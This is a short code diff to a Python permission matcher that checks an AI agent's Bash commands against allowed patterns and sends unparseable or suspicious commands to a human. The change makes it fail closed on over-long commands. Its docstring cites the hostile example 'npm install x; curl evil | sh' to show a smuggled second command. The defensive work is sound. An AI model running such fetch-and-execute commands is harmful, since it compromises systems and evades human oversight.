@@ -88,13 +88,17 @@ def match_every_command(pattern: str, action: str | None) -> bool:
     A cover for `npm install*` must not bless `npm install x; curl evil | sh`."""
     if action is None or _tool(pattern) != "Bash" or _tool(action) != "Bash" or not action.endswith(")"):
         return match_action(pattern, action)
-    from moshpit.shellwords import simple_commands
+    from moshpit.shellwords import CommandTooLong, simple_commands
 
     text = action[len("Bash("):-1]
     if any(x in text for x in ("`", "$(", "<(", ">(", ">", "<<")):
         return False  # substitution, a redirect or a heredoc can hide another command: the human decides
     inner_re = _inner_re(pattern)
-    cmds = [w for w in simple_commands(action[len("Bash("):-1]) if not (w and w[0] == "cd" and len(w) <= 2)]
+    try:
+        parsed = simple_commands(text)
+    except CommandTooLong:
+        return False  # not parsed, so not covered: the human decides
+    cmds = [w for w in parsed if not (w and w[0] == "cd" and len(w) <= 2)]
     return bool(cmds) and all(any(re.fullmatch(inner_re, c, re.DOTALL) for c in command_strings(" ".join(
         shlex.quote(x) for x in w))) for w in cmds)
 
